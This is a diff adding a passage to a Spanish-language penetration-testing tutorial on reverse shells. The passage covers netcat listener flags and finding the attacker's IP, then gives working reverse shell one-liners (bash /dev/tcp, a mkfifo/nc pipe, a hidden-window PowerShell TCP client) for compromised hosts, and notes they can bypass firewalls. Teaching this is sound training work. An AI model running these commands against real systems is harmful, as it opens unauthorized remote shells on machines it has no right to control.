@@ -219,8 +219,54 @@ El primer paso es iniciar un escucha netcat en un puerto de nuestra elección:
 
 Las banderas que estamos usando son las siguientes:
 
-Bandera Descripción
 * -l - Modo de escucha, esperar a que una conexión se conecte a nosotros.
 * -v - Modo detallado, para saber cuándo recibimos una conexión.
 * -n - Deshabilitar la resolución de DNS y solo conectarse desde/a IPs, para acelerar la conexión.
 * -p - [puerto] El número de puerto netcat está escuchando, y la conexión inversa debe ser enviada a.
+
+Ahora que tenemos un escucha netcat esperando una conexión, podemos ejecutar el comando de shell inverso que se conecta a nosotros.
+
+### Reconexión a la dirección IP 
+
+Primero necesitamos encontrar la IP de nuestro sistema para enviar la conexión inversa, podemos encontrar nuestra IP con los siguientes comandos:
+
+`$> ifconfig`
+
+`$> ip a  `
+
+![image](https://user-images.githubusercontent.com/115948997/225820326-8c5a23f9-7126-421d-a2e8-10aa69e07eca.png)
+
+En nuestro ejemplo, la IP que nos interesa está bajo la interfaz tun0.
+
+### Shell Inversa por comando
+
+El comando que ejecutamos depende del sistema operativo que se ejecuta el host comprometido, es decir, Linux o Windows, y a las aplicaciones y comandos podemos acceder. 
+
+La página de [Payload  All The Things](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  tiene una lista completa de comandos de shell inversos que podemos usar que cubren una amplia gama de opciones dependiendo de nuestro host comprometido.
+
+Ciertos comandos de shell inversa son más confiables que otros, los siguientes comandos son bastante confiables que podemos usar para obtener una conexión inversa utilizando bash en hosts comprometidos con Linux, y Powershell en hosts comprometidos con Windows:
+
+`$> bash -c 'bash -i >& /dev/tcp/[ip]/[puerto] 0>&1'`
+
+![image](https://user-images.githubusercontent.com/115948997/225822608-eb1ee10a-83ee-4c37-8dd6-5c00e1cf0c5d.png)
+
+
+`$> rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc [ip] [puerto] >/tmp/f`
+
+![image](https://user-images.githubusercontent.com/115948997/225822659-ffaa9663-f2f2-4a2a-930e-99e4d29a70db.png)
+
+
+`PS> powershell -NoP -NonI -W Hidden -Exec Bypass -Command New-Object System.Net.Sockets.TCPClient("[IP]",[PUERTO]);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2  = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()`
+
+![image](https://user-images.githubusercontent.com/115948997/225822705-5f7f3759-4658-4c83-8dd9-92bbf261f308.png)
+
+Podemos utilizar el exploit que tenemos sobre el host remoto para ejecutar uno de los comandos anteriores, es decir, a través de un exploit de Python o un módulo de Metasploit, para obtener una conexión inversa. Una vez que lo hagamos, debemos recibir una conexión en nuestro puerto de escucha en netcat:
+
+![image](https://user-images.githubusercontent.com/115948997/225822889-72de6b4a-febf-4973-810c-0dd312d4fcf3.png)
+
+Como podemos ver, después de recibir una conexión en nuestro netcat, pudimos escribir nuestro comando y obtener directamente su salida, justo en nuestra máquina.
+
+Un Shell inverso es útil cuando queremos obtener una conexión rápida y confiable a nuestro host comprometido, además de que es capaz de evadir protecciones de tipo firewall. 
+
+Sin embargo, un Shell inverso puede ser muy frágil, una vez que el comando de shell inverso se detiene, o si perdemos nuestra conexión por cualquier razón, tendríamos que usar el exploit inicial para ejecutar el comando de shell inverso nuevamente y recuperar nuestro acceso.
+
